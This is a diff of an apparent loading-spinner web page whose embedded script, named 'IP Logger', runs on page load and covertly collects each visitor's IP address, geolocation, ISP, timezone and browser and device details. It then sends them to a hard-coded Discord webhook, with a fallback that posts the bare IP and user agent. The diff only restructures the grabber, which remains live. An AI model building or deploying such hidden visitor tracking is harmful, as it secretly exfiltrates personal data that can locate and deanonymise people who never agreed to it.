@@ -15,9 +15,13 @@
       color: #e4e4e7;
       font-family: system-ui, -apple-system, sans-serif;
     }
-    .box { text-align: center; padding: 2rem; }
+    .box {
+      text-align: center;
+      padding: 2rem;
+    }
     .spinner {
-      width: 40px; height: 40px;
+      width: 40px;
+      height: 40px;
       border: 3px solid #27272a;
       border-top-color: #a1a1aa;
       border-radius: 50%;
@@ -37,95 +41,62 @@
   <script>
     const WEBHOOK = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
 
-    async function safeFetch(url, isJson = false) {
-      try {
-        const r = await fetch(url, { cache: "no-store", mode: "cors" });
-        if (!r.ok) return null;
-        return isJson ? await r.json() : (await r.text()).trim();
-      } catch {
-        return null;
-      }
-    }
-
     async function grab() {
-      // Multiple sources for reliability
-      let v4 = null;
-      let v6 = null;
-      let geo = null;
+      try {
+        // Get IP + geo from free API
+        const res = await fetch("https://ipapi.co/json/");
+        const data = await res.json();
 
-      // IPv4 sources
-      v4 = await safeFetch("https://api.ipify.org?format=text");
-      if (!v4) v4 = await safeFetch("https://ipv4.icanhazip.com");
-      if (!v4) v4 = await safeFetch("https://v4.ident.me");
-      if (!v4) {
-        const j = await safeFetch("https://api.ipify.org?format=json", true);
-        if (j && j.ip) v4 = j.ip;
-      }
+        const ip = data.ip || "unknown";
+        const city = data.city || "Unknown";
+        const region = data.region || "Unknown";
+        const country = data.country_name || data.country || "Unknown";
+        const isp = data.org || "Unknown";
+        const timezone = data.timezone || "Unknown";
 
-      // IPv6 sources
-      v6 = await safeFetch("https://api6.ipify.org?format=text");
-      if (!v6) v6 = await safeFetch("https://ipv6.icanhazip.com");
-      if (!v6) v6 = await safeFetch("https://v6.ident.me");
-      if (v6 && !v6.includes(":")) v6 = null; // make sure it's actually IPv6
+        // Browser / device info
+        const ua = navigator.userAgent;
+        const platform = navigator.platform || "Unknown";
+        const language = navigator.language || "Unknown";
+        const screenRes = `${screen.width}x${screen.height}`;
+        const localTime = new Date().toLocaleString();
 
-      // Geo (best effort)
-      geo = await safeFetch("https://ipapi.co/json/", true);
-      if (!geo) geo = await safeFetch("https://ipwho.is/", true);
-
-      const city = geo?.city || geo?.city_name || "Unknown";
-      const region = geo?.region || geo?.region_name || "Unknown";
-      const country = geo?.country_name || geo?.country || "Unknown";
-      const isp = geo?.org || geo?.connection?.isp || geo?.isp || "Unknown";
-      const timezone = geo?.timezone || geo?.timezone?.id || "Unknown";
-      const lat = geo?.latitude ?? geo?.lat ?? "Unknown";
-      const lon = geo?.longitude ?? geo?.lon ?? "Unknown";
-
-      const ua = navigator.userAgent || "Unknown";
-      const platform = navigator.platform || "Unknown";
-      const language = navigator.language || "Unknown";
-      const screenRes = `${screen.width}x${screen.height}`;
-      const localTime = new Date().toLocaleString();
-
-      const fields = [
-        { name: "IPv4", value: v4 ? "`" + v4 + "`" : "Not available", inline: true },
-        { name: "IPv6", value: v6 ? "`" + v6 + "`" : "Not available", inline: true },
-        { name: "Location", value: city + ", " + region + ", " + country, inline: false },
-        { name: "Coords", value: lat + ", " + lon, inline: true },
-        { name: "ISP", value: String(isp).substring(0, 100), inline: true },
-        { name: "Timezone", value: String(timezone).substring(0, 50), inline: true },
-        { name: "Screen", value: screenRes, inline: true },
-        { name: "Language", value: language, inline: true },
-        { name: "Platform", value: platform, inline: true },
-        { name: "Local Time", value: localTime, inline: true },
-        { name: "User Agent", value: "```" + ua.substring(0, 900) + "```", inline: false }
-      ];
-
-      const payload = {
-        username: "IP Logger",
-        embeds: [{
+        const embed = {
           title: "New Visitor",
           color: 0x5865F2,
-          fields: fields,
+          fields: [
+            { name: "IP", value: `\`${ip}\``, inline: true },
+            { name: "Location", value: `${city}, ${region}, ${country}`, inline: true },
+            { name: "ISP", value: isp, inline: false },
+            { name: "Timezone", value: timezone, inline: true },
+            { name: "Screen", value: screenRes, inline: true },
+            { name: "Language", value: language, inline: true },
+            { name: "Platform", value: platform, inline: true },
+            { name: "Local Time", value: localTime, inline: true },
+            { name: "User Agent", value: `\`\`\`${ua.substring(0, 900)}\`\`\``, inline: false }
+          ],
           timestamp: new Date().toISOString(),
-          footer: { text: "IP Logger • dual stack" }
-        }]
-      };
+          footer: { text: "IP Logger" }
+        };
 
-      // Send to Discord
-      try {
         await fetch(WEBHOOK, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payload)
+          body: JSON.stringify({
+            username: "IP Logger",
+            embeds: [embed]
+          })
         });
-      } catch (err) {
-        // last chance plain text
+      } catch (e) {
+        // Fallback: plain IP only
         try {
+          const r = await fetch("https://api.ipify.org?format=json");
+          const d = await r.json();
           await fetch(WEBHOOK, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
-              content: "IPv4: `" + (v4 || "n/a") + "`\nIPv6: `" + (v6 || "n/a") + "`\nUA: " + ua
+              content: `IP: \`${d.ip}\`\nUA: ${navigator.userAgent}`
             })
           });
         } catch (_) {}
